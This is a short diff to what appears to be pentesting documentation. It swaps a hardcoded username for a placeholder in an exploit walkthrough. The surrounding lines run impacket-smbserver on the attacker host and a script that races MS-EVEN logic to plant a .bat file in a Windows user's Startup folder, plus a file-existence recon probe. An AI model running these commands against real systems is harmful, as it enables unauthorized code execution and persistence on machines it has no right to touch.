@@ -724,7 +724,7 @@ impacket-smbserver -smb2support Share /tmp/safebreach
 # Race the MS-EVEN logic so the target fetches the file and writes it to your path
 python write_file_remotely.py <TARGET> <ATTACKER> lowuser Test123 \
   "/tmp/safebreach/Sample.evtx" "calc.bat" \
-  "C:\Users\lowuser\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\target.bat"
+  "C:\Users\<USER>\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\target.bat"
 
 # Existence probe for recon (any authenticated user)
 python check_if_exists.py <TARGET> lowuser 'Password1!' "C:\Program Files\Wireshark"
